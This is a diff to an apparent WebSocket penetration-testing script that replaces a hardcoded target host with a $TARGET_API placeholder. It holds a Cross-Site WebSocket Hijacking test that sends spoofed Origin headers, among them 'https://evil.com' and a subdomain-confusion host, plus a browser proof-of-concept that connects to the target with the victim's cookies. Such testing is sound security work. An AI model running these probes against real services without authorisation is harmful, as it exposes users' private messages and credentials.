@@ -61,7 +61,7 @@ import json
 import ssl
 import time
 
-WS_URL = "wss://target-api.example.com/ws"
+WS_URL = "wss://$TARGET_API/ws"
 AUTH_TOKEN = "Bearer <token>"
 
 # Capture and analyze the WebSocket handshake
@@ -175,10 +175,10 @@ async def test_cswsh():
     origins_to_test = [
         None,                                    # No Origin header
         "https://evil.com",                      # Attacker domain
-        "https://target-api.example.com.evil.com",  # Subdomain confusion
+        "https://$TARGET_API.evil.com",  # Subdomain confusion
         "null",                                  # Null origin (sandboxed iframe)
-        "https://target-api.example.com",        # Legitimate origin
-        "http://target-api.example.com",         # HTTP downgrade
+        "https://$TARGET_API",        # Legitimate origin
+        "http://$TARGET_API",         # HTTP downgrade
     ]
 
     print("=== CSWSH Testing ===\n")
@@ -193,7 +193,7 @@ async def test_cswsh():
                 await ws.send(json.dumps({"type": "get_messages"}))
                 resp = await asyncio.wait_for(ws.recv(), timeout=5)
 
-                if origin and origin != "https://target-api.example.com":
+                if origin and origin != "https://$TARGET_API":
                     print(f"[CSWSH] Origin '{origin}' -> ACCEPTED (data received)")
                 else:
                     print(f"[OK] Origin '{origin}' -> Accepted (legitimate)")
@@ -215,7 +215,7 @@ CSWSH_POC = """
 // If the server doesn't validate Origin, the victim's browser will
 // send cookies/credentials and the attacker receives the data
 
-var ws = new WebSocket("wss://target-api.example.com/ws");
+var ws = new WebSocket("wss://$TARGET_API/ws");
 
 ws.onopen = function() {
     console.log("Connected to target WebSocket");
